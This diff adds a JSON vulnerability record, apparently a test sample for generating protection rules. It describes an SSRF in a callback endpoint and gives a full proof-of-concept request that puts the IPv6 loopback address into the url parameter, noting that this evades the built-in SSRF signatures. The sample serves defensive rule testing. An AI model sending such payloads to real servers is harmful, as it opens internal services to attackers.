@@ -1,0 +1,19 @@
+{
+  "vuln_id": "VULN-2026-0050",
+  "vuln_type": "ssrf",
+  "cwe": "CWE-918",
+  "title": "回调接口 IPv6 回环地址 SSRF",
+  "severity": "high",
+  "target": {"scheme": "https", "host": "proxy.example.com", "port": 443},
+  "poc": {
+    "method": "GET",
+    "uri": "https://proxy.example.com/fetch?url=http%3A%2F%2F%5B%3A%3A1%5D%3A8080%2F",
+    "headers": {
+      "User-Agent": "Mozilla/5.0",
+      "Referer": "https://proxy.example.com/"
+    },
+    "query": {"url": "http://[::1]:8080/"},
+    "client_ip": "198.51.100.194"
+  },
+  "description": "边界样本：IPv6 回环地址不匹配内置 SSRF 特征，仅生成结构性防护规则"
+}
